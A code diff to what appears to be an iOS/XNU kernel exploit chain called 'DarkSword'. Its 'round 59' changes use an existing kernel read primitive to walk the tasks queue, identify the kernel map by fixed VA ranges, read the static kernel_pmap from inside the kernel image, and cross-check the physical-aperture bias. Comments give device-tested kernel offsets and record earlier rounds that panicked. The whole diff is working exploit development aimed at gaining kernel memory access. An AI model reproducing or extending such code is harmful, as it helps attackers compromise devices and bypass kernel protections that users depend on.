@@ -201,14 +201,38 @@ static bool ds_in_kernel_image(uint64_t p, uint64_t kernel_base) {
     return kernel_base != 0 && p >= kernel_base && p < kernel_base + DS_IMAGE_MAX;
 }
 
+// Round 59: identify the KERNEL map by its links range, which on this build holds the
+// fixed compile-time kernel VM constants (device log 2026-12-08, rc=-106 run: start
+// 0xffffffdc00000000, end 0xfffffffbffffffff — the region containing the zone map and
+// the image). A garbage map candidate would have to reproduce BOTH constants to pass.
+static bool ds_map_is_kernel_vm_range(uint64_t start, uint64_t end) {
+    return start >= 0xFFFFFFDC00000000ULL && start < 0xFFFFFFDD00000000ULL &&
+           end >= 0xFFFFFFFB00000000ULL && end < 0xFFFFFFFC00000000ULL;
+}
+
 static bool ds_pmap_root_pair_ok(uint64_t pmap, uint64_t kernel_base,
+                                 uint64_t expected_bias, bool allow_image,
                                  uint64_t *out_bias, const char **why) {
     *why = "implausible";
     if (!ds_kaddr_plausible(pmap)) { return false; }
     // Round 58: refuse an image-internal candidate BEFORE it is dereferenced — the
     // panics dereferenced stale candidates that landed in image segment-gap holes.
+    //
+    // Round 59 exception, device-proven necessary (DarkSwordLog 2026-12-08, rc=-106
+    // run): the kernel map's pmap field holds the STATIC kernel_pmap global — the ONE
+    // pmap that legitimately lives inside the image (kernel_map+0x40 = kernel_base +
+    // 0x24F8770, 0x278 B from the device-proven tasks-queue head, same live __DATA
+    // page). The kernel scan passes allow_image only after identifying the kernel map
+    // by its fixed kernel-VM links range, so the targeted read happens in exactly one
+    // structural situation, on a live global the kernel itself uses. Every downstream
+    // round-58 check still applies (tte outside the image, ttep DRAM PA, alignment),
+    // plus the bias cross-check against the self pmap measured this boot.
     *why = "candidate inside the kernel image";
-    if (ds_in_kernel_image(pmap, kernel_base)) { return false; }
+    if (ds_in_kernel_image(pmap, kernel_base)) {
+        if (!allow_image) { return false; }
+        DS_LOG("chain: image-resident pmap %#llx = static kernel_pmap — targeted read",
+               (unsigned long long)pmap);
+    }
     uint64_t tte = ds_read_ptr_checked(pmap + 0x00, "pmap.tte");
     uint64_t ttep = ds_read_ptr_checked(pmap + 0x08, "pmap.ttep");
     DS_LOG("chain: pmap %#llx tte %#llx ttep %#llx",
@@ -232,6 +256,13 @@ static bool ds_pmap_root_pair_ok(uint64_t pmap, uint64_t kernel_base,
     // (ptov_base - phys_base, both page-aligned).
     if ((tte & 0x3FULL) != 0 || (ttep & 0x3FULL) != 0) { return false; }
     if ((bias & DS_PAGE_MASK) != 0) { return false; }
+    // Round 59: when the self pmap already measured the aperture bias this boot, the
+    // kernel root must translate with the SAME bias — a stale/garbage (tte, ttep) pair
+    // cannot coincide on a measured 64-bit constant.
+    if (expected_bias != 0 && bias != expected_bias) {
+        *why = "bias mismatch vs self pmap";
+        return false;
+    }
     *out_bias = bias;
     *why = "ok";
     return true;
@@ -258,7 +289,7 @@ static uint64_t ds_resolve_pmap(const ds_branch *branch, uint64_t task,
             const uint64_t pmap = ds_read_ptr_checked(map + ds_map_pmap_candidates[p], "map.pmap");
             const char *why = "";
             uint64_t bias = 0;
-            if (ds_pmap_root_pair_ok(pmap, kernel_base, &bias, &why)) {
+            if (ds_pmap_root_pair_ok(pmap, kernel_base, 0, false, &bias, &why)) {
                 DS_LOG("chain: pmap %#llx ACCEPTED (map@0x%llx pmap@+0x%llx, root bias %#llx)",
                        (unsigned long long)pmap, (unsigned long long)map_off,
                        (unsigned long long)ds_map_pmap_candidates[p], (unsigned long long)bias);
@@ -340,8 +371,11 @@ static bool ds_test_kernel_pmap(uint64_t pmap, uint64_t kernel_base, uint64_t bi
 /// the kernel-map hop is identified by ITS OWN links invariant (kernel map: start
 /// inside the kernel VA range, start < end — vm_map.h:207-212 — the kernel map is
 /// the ONLY map whose links cover kernel VAs), and the pmap hop by the (tte, ttep)
-/// pair plus the full alias proof deciding.
-static bool ds_kernel_task_scan(uint64_t task, uint64_t kernel_base, uint64_t probe_va,
+/// pair plus the full alias proof deciding. Round 59: when the scanned map matches
+/// the FIXED kernel-VM links constants, image-resident pmap candidates are allowed
+/// (the static kernel_pmap) and the root must translate with the self pmap's bias.
+static bool ds_kernel_task_scan(uint64_t task, uint64_t kernel_base,
+                                uint64_t expected_bias, uint64_t probe_va,
                                 ds_pmap_candidate *out) {
     for (size_t m = 0; m < ds_task_map_count; m++) {
         if (ds_krw_faulted) { return false; }
@@ -357,12 +391,17 @@ static bool ds_kernel_task_scan(uint64_t task, uint64_t kernel_base, uint64_t pr
                (unsigned long long)map, (unsigned long long)start,
                (unsigned long long)end);
         if (!ds_kernel_va(start) || end <= start) { continue; }
+        // Round 59: allow the static kernel_pmap only for a map whose links match the
+        // fixed kernel-VM constants (device: start 0xffffffdc00000000 end
+        // 0xfffffffbffffffff) — garbage maps never reproduce both.
+        const bool kernel_vm_map = ds_map_is_kernel_vm_range(start, end);
         for (size_t p = 0; p < ds_map_pmap_count; p++) {
             if (ds_krw_faulted) { return false; }
             const uint64_t pmap = ds_read_ptr_checked(map + ds_map_pmap_candidates[p], "map.pmap");
             const char *why = "";
             uint64_t bias = 0;
-            if (!ds_pmap_root_pair_ok(pmap, kernel_base, &bias, &why)) {
+            if (!ds_pmap_root_pair_ok(pmap, kernel_base, expected_bias, kernel_vm_map,
+                                      &bias, &why)) {
                 DS_LOG("chain: kernel pmap@+0x%llx = %#llx rejected (%s)",
                        (unsigned long long)ds_map_pmap_candidates[p],
                        (unsigned long long)pmap, why);
@@ -374,21 +413,24 @@ static bool ds_kernel_task_scan(uint64_t task, uint64_t kernel_base, uint64_t pr
     return false;
 }
 
-static bool ds_find_kernel_pmap(uint64_t self_task,
-                                uint64_t kernel_base, uint64_t probe_va,
+static bool ds_find_kernel_pmap(uint64_t self_task, uint64_t kernel_base,
+                                uint64_t expected_bias, uint64_t probe_va,
                                 ds_pmap_candidate *out) {
     // kernel_task's pmap is the kernel pmap. Round 56: identify kernel_task
     // STRUCTURALLY while walking the tasks queue — the kernel map is the only map
     // whose links start AND end are kernel VAs, so every visited task is tested by
     // ds_kernel_task_scan in BOTH queue directions (+0x30 next / +0x38 prev).
     //
-    // NOTHING in the kernel image is ever read. The queue head is a static object
-    // in the image (device-proven at kernel_base + 0x24F84F8) and image pages have
-    // unmapped holes, while the primitive is not fault-safe: rounds 54/55 panicked
-    // ("Unexpected fault in kernel static region") on a speculative image read and
-    // on an under-aperture table VA (L2 at PA 0x7e1bab000, 0.5 GiB below the DRAM
-    // base — the aperture maps [gPhysBase, gPhysTop) only). A pointer that would
-    // step onto the image (>= kernel_base) ends the walk UNREAD.
+    // The kernel image stays no-read EXCEPT for one round-59 targeted read: the
+    // static kernel_pmap behind kernel_map+0x40, allowed only after the map matched
+    // the fixed kernel-VM links constants. Everything else holds: the queue head is
+    // a static object in the image (device-proven at kernel_base + 0x24F84F8) and
+    // image pages have unmapped holes, while the primitive is not fault-safe —
+    // rounds 54/55 panicked ("Unexpected fault in kernel static region") on a
+    // speculative image read and on an under-aperture table VA (L2 at PA
+    // 0x7e1bab000, 0.5 GiB below the DRAM base — the aperture maps
+    // [gPhysBase, gPhysTop) only). A pointer that would step onto the image
+    // (>= kernel_base) ends the walk UNREAD.
     for (size_t d = 0; d < 2; d++) {
         const uint64_t link_off = DS_TASKS_OFFSET + (d == 0 ? 0 : 8);
         uint64_t cur = self_task;
@@ -403,7 +445,7 @@ static bool ds_find_kernel_pmap(uint64_t self_task,
                        (unsigned long long)link_off, (unsigned long long)next);
                 break;
             }
-            if (ds_kernel_task_scan(next, kernel_base, probe_va, out)) { return true; }
+            if (ds_kernel_task_scan(next, kernel_base, expected_bias, probe_va, out)) { return true; }
             cur = next;
         }
         if (ds_krw_faulted) { return false; }
@@ -438,10 +480,13 @@ int ds_chain_resolve(const ds_branch *branch, uint64_t kernel_base, ds_chain_res
 
     // Kernel pmap: user roots do NOT cover the kernel region (round 49), so the
     // aperture root must come from kernel_task. Probe with proc_ro when split (or
-    // kernel_base when pre-split — any kernel address works).
+    // kernel_base when pre-split — any kernel address works). Round 59: pass the
+    // self pmap's measured bias — the kernel root must translate with the SAME
+    // aperture constant, and kernel_map+0x40 (the static kernel_pmap) becomes the
+    // one allowed image-resident candidate.
     const uint64_t probe_va = (proc_ro != 0) ? proc_ro : kernel_base;
     ds_pmap_candidate kernel_pmap = {0};
-    if (!ds_find_kernel_pmap(task, kernel_base, probe_va, &kernel_pmap)) {
+    if (!ds_find_kernel_pmap(task, kernel_base, bias, probe_va, &kernel_pmap)) {
         return DS_RC_PHYSMAP;
     }
     out->kernel_pmap = kernel_pmap.pmap;
